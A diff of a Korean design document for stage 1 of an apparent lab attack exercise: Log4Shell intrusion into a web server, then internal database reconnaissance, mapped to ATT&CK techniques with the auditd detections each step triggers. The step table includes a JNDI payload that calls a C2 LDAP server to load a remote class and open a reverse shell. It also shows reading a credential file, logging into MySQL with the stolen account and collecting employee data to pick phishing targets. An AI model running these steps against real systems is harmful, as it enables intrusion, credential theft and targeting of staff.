@@ -1,6 +1,7 @@
 # 1단계 — 웹 침투(Log4Shell) · 내부 DB 정보 수집 (① · ①-2)
 
-> **담당:** R-ATK (+ R-AWS 지원) · **코드:** `attack/stage1-log4shell-db/` (`log4shell-jndi-exploit.sh`, `db-enum-webapp-user.sql`) · **ATT&CK:** T1190, T1059.004, T1552.001, T1078, T1213, T1589.002
+> **담당:** R-ATK (+ R-AWS 지원) · **코드:** `attack/stage1-log4shell-db/` (`log4shell-jndi-exploit.sh`, `db-enum-webapp-user.sql`) · **근거:** `project-plan.md` §3 · **상태:** 설계 확정 (기준일 2026-12-07)
+> **ATT&CK:** T1190, T1059.004, T1552.001, T1078, T1213, T1589.002
 
 ## 1. 목표와 성공 조건
 
@@ -54,12 +55,12 @@ sequenceDiagram
 | A1-03 | 웹 EC2가 C2 EC2의 LDAP 참조 서버에 질의 → 원격 클래스 로드 → 리버스셸 | 웹 EC2(`10.30.20.10`) → C2 EC2(`10.30.10.20`:1389·8888·4444) VPC 로컬 경로. C2 EC2 ← SSH 리버스 터널 ← Kali | JNDI 페이로드: `${jndi:ldap://10.30.10.20:1389/...}`. 셸 연결만 수행 |
 | A1-04 | 셸 정찰: `id`, `hostname`, `ip a`, 프로세스·네트워크 확인 | 웹 EC2 내부 | auditd `web_app_exec` 발생 |
 | A1-05 | `cat /etc/skylogis/application.properties` → `webapp_user` 획득 | 웹 EC2 내부 | auditd `skylogis_cred_access` |
-| A1-06 | DB 접속 (EC2의 MySQL 클라이언트 또는 업로드한 정적 클라이언트, 혹은 Kali에서 터널) → `SHOW TABLES;` | 웹 EC2 → WireGuard → `SKY-FW01` → `SKY-DB01:3306` | 출발지 `10.30.20.10`으로 기록됨 |
+| A1-06 | 리버스셸에서 EC2의 `mysql` 클라이언트로 DB 접속 → `SHOW TABLES;` | 웹 EC2 → WireGuard → `SKY-FW01` → `SKY-DB01:3306` | 출발지 `10.30.20.10`으로 기록됨. auditd `web_app_exec`에 `mysql` 프로세스 |
 | A1-07 | `SELECT employee_no, employee_name, department, work_email FROM employees;` | 동일 | 피싱 수신자·사칭 대상 선정 근거 |
 | A1-08 | `SELECT * FROM shipment_recipients LIMIT 1;` → `ERROR 1142` | 동일 | 접근 한계 확인 (화면 캡처) |
-| A1-09 | (선택) `partners`·`shipments` 조회, API 서버(`10.20.30.30:5000`) 존재 확인 | 동일 | `application.properties`의 API 주소 노출 |
+| A1-09 | `partners`·`shipments` 조회, API 서버(`10.20.30.30:5000`) 존재 확인 | 동일 | `application.properties`의 API 주소 노출 |
 
-> 셸은 이후 4단계(포털 파일 교체)까지 유지하거나 재획득한다.
+> C2 EC2 상시 가동(D-43)이므로 SSH 리버스 터널만 유지하면, 필요 시 동일 JNDI 페이로드 재전송으로 셸을 재획득할 수 있다. 셸은 이후 4단계(포털 파일 교체)까지 사용한다.
 
 ## 4. 남는 증거
 
